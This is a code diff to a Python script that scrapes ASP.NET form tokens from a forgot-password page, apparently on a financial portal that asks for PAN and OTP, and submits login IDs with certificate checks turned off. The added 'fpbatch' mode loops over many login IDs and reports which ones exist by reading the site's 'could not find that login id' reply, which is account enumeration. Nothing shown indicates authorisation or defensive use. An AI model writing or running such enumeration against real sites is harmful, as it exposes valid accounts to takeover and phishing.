@@ -21,24 +21,35 @@ def txt(h):
     t=re.sub(r"\s+"," ",t)
     return t.strip()
 
-def report(tag,r):
+def report(tag,r,quiet=False):
     t=r.text
     body=txt(t)
     flags=[]
-    low=t.lower()
     for k in ["not found","no account","invalid","does not exist","locked","attempt","security question","verify pan","pan","otp","step 02","step 2","create password","security answer","welcome","dashboard","logout","sign out","incorrect","captcha"]:
         if k in body.lower(): flags.append(k)
+    if quiet:
+        print("RES "+tag+" st="+str(r.status_code)+" len="+str(len(t))+" flags="+json.dumps(flags))
+        return
     print("#### "+tag)
     print("STATUS="+str(r.status_code)+" LEN="+str(len(t))+" URL="+r.url)
     print("FLAGS="+json.dumps(flags))
     print("BODY="+body[-1200:])
     print()
 
-def fp(login):
+def fp(login,quiet=False):
     s=sess(); h=s.get(FP,verify=False,timeout=25).text
     data={"__VIEWSTATE":fld(h,"__VIEWSTATE"),"__VIEWSTATEGENERATOR":fld(h,"__VIEWSTATEGENERATOR"),"__VIEWSTATEENCRYPTED":fld(h,"__VIEWSTATEENCRYPTED"),"__EVENTVALIDATION":fld(h,"__EVENTVALIDATION"),"hdnToken":fld(h,"hdnToken"),"txtLogin":login,"btnFind":"Continue"}
     r=s.post(FP,data=data,verify=False,timeout=25)
-    report("FP login="+login,r)
+    if quiet:
+        body=txt(r.text)
+        found = "could not find that login id" not in body.lower()
+        extra=""
+        if found:
+            q=re.search(r"(Step 02.{0,200})",body)
+            extra=" SNIP="+(q.group(0) if q else body[-500:])
+        print("FPCHECK login="+login+" found="+str(found)+" st="+str(r.status_code)+" len="+str(len(r.text))+extra)
+    else:
+        report("FP login="+login,r)
 
 def sup(u,p):
     s=sess(); h=s.get(SUP,verify=False,timeout=25).text
@@ -55,5 +66,7 @@ def pan(u,p):
 if __name__=="__main__":
     a=sys.argv[1]
     if a=="fp": fp(sys.argv[2])
+    elif a=="fpbatch":
+        for u in sys.argv[2:]: fp(u,True)
     elif a=="sup": sup(sys.argv[2],sys.argv[3])
     elif a=="pan": pan(sys.argv[2],sys.argv[3])
